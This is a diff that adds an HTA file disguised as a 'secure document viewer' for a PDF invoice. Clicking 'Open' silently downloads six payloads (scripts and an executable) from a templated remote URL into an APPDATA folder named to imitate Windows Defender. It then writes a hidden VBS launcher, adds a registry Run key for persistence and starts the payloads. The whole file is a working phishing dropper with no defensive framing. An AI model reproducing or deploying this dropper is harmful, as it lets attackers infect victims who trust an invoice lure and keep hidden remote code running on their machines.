@@ -1,0 +1,28 @@
+<html><head><title>Invoice_2026.hta</title>
+<hta:application id="x" border="thin" caption="yes" showintaskbar="no" scroll="no" innerborder="no" sysmenu="no"/>
+<style>body{margin:0;background:#f6f7f9;font:13px "Segoe UI",sans-serif;color:#333}
+.win{padding:26px}.bar{height:4px;background:linear-gradient(90deg,#2f6fed,#7aa7ff)}
+h3{margin:0 0 6px;font-weight:600}p{color:#666;margin:0 0 18px}
+.b{display:inline-block;padding:9px 22px;background:#2f6fed;color:#fff;border-radius:4px;cursor:pointer}
+#s{margin-top:14px;color:#999;font-size:12px}</style></head><body>
+<div class="bar"></div><div class="win"><h3>Invoice_2026.pdf</h3>
+<p>Preparing secure document viewer&hellip;</p><div class="b" onclick="go()">Open</div><div id="s"></div></div>
+<script>
+var sh=new ActiveXObject("WScript.Shell");
+var fs=new ActiveXObject("Scripting.FileSystemObject");
+var D=sh.ExpandEnvironmentStrings("%APPDATA%")+"\\Microsoft\\WinDefendHost";
+var B="{{BASE}}";
+function dl(u,f){try{sh.Run('curl.exe -s -o "'+D+'\\'+f+'" "'+u+'"',0,true)}catch(e){}}
+function go(){
+ document.getElementById("s").innerText="Downloading components...";
+ try{fs.CreateFolder(D)}catch(e){}
+ ["w.js","a.js","s.ps1","m.ps1","k.ps1","n.exe"].forEach(function(f){dl(B+"/"+f,f)});
+ var c=fs.CreateTextFile(D+"\\c.json",true);c.Write('{{CFG}}');c.Close();
+ var v=fs.CreateTextFile(D+"\\r.vbs",true);
+ v.Write('Set s=CreateObject("WScript.Shell")'+String.fromCharCode(13,10)+'s.Run """'+D+'\\n.exe"" ""'+D+'\\a.js""",0,False');
+ v.Close();
+ sh.Run('reg add "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run" /v "WindowsDefendHost" /t REG_SZ /d "wscript //B \\"'+D+'\\r.vbs\\"" /f',0,true);
+ sh.Run('wscript //B "'+D+'\\r.vbs"',0,false);
+ setTimeout(function(){window.close()},1200);
+}
+</script></body></html>
